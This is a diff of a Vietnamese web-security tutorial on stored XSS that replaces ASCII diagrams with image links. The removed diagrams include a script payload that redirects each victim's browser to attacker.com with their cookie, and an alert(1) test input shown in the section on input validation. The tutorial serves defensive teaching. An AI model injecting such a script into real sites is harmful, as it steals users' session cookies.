@@ -16,17 +16,9 @@
   - **submit**: gửi bình luận;
   - **fetch**: lấy các bình luận mới nhất.
 
-```
-  User ──submit comment──► Web App ──► DB: bảng USER_COMMENT
-                                          ┌─────────────────────────┐
-                                          │ COMMENT                 │
-                                          ├─────────────────────────┤
-                                          │ Hello everyone!         │
-                                          │ Great product           │
-                                          │ ...                     │
-                                          └─────────────────────────┘
-  1000 users ◄──fetch latest comments── Web App ◄── DB
-```
+![Lưu và hiển thị bình luận qua Web App và DB](images/36-01-comment-store-and-fetch.png)
+
+<sub>Nguồn Mermaid: [images/36-01-comment-store-and-fetch.mmd](images/36-01-comment-store-and-fetch.mmd)</sub>
 
 **Code của trang web:** lấy các bình luận mới nhất từ DB và **hiển thị mỗi bình luận trong một đoạn `<p>`**:
 
@@ -58,30 +50,15 @@ Nice chat everyone!
 
 Ứng dụng được thiết kế để bình luận **đi vào DB trước**, lưu ở bảng **`USER_COMMENT`**, cột **`COMMENT`**:
 
-```
-  ┌───────────────────────────────────────────────────────────────┐
-  │ COMMENT                                                       │
-  ├───────────────────────────────────────────────────────────────┤
-  │ Hello everyone!                                               │
-  │ Great product                                                 │
-  │ ...                                                           │
-  │ Nice chat everyone! <script>window.location="http://attacker  │ ← bình luận thứ N
-  │ .com/?cookie="+document.cookie</script>                       │   CHỨA SCRIPT
-  └───────────────────────────────────────────────────────────────┘
-```
+![Bảng COMMENT chứa bình luận có script độc hại](images/36-02-comment-table-with-script.png)
+
+<sub>Nguồn Mermaid: [images/36-02-comment-table-with-script.mmd](images/36-02-comment-table-with-script.mmd)</sub>
 
 Khi **bất kỳ user nào** lấy danh sách bình luận mới nhất:
 
-```
-  DB ──► Web App ──HTML response──► Browser của user 1 ──render──► CHẠY SCRIPT 💀
-                                ──► Browser của user 2 ──render──► CHẠY SCRIPT 💀
-                                ──► ...
-                                ──► Browser của user 1000 ─────► CHẠY SCRIPT 💀
-                                                                    │
-                    GET http://attacker.com/?cookie=<cookie của từng nạn nhân>
-                                                                    ▼
-                                                            🕵️ attacker.com
-```
+![Stored XSS chạy trên trình duyệt mọi user và gửi cookie cho attacker](images/36-03-stored-xss-spread.png)
+
+<sub>Nguồn Mermaid: [images/36-03-stored-xss-spread.mmd](images/36-03-stored-xss-spread.mmd)</sub>
 
 1. User nhận về **HTML response**, gồm **văn bản** kẻ tấn công gửi **cùng với đoạn script**.
 2. Có **1000 user** đang theo dõi bình luận, và **tất cả** đều nhận response này.
@@ -109,16 +86,9 @@ Có **nhiều cách** chống XSS. **Cách cơ bản nhất** là **kiểm tra �
 | **Tốt nhất** | Phát hiện **ký tự XSS**, ví dụ **dấu ngoặc nhọn `<` `>`** hay bất kỳ ký tự nào **có thể dẫn tới thực thi script** (tức **không phải văn bản thuần**), thì **từ chối toàn bộ message** |
 | **Ít nhất** | **Lọc bỏ** các ký tự đó, hoặc **biến đổi** chúng thành **ký tự vô hại** không thể thực thi như script |
 
-```
-  Đầu vào:  Nice chat! <script>alert(1)</script>
-                │
-                ▼  web application kiểm tra
-   ┌────────────┴──────────────┬─────────────────────────────────────────┐
-   ▼                           ▼                                         ▼
- TỪ CHỐI                    LỌC BỎ                                BIẾN ĐỔI (encode)
- 400 Bad Request            "Nice chat! alert(1)"                 "Nice chat! &lt;script&gt;alert(1)&lt;/script&gt;"
-                                                                  → trình duyệt HIỂN THỊ chữ, không chạy
-```
+![Ba cách xử lý đầu vào: từ chối, lọc bỏ, biến đổi](images/36-04-input-validation-options.png)
+
+<sub>Nguồn Mermaid: [images/36-04-input-validation-options.mmd](images/36-04-input-validation-options.mmd)</sub>
 
 ---
 
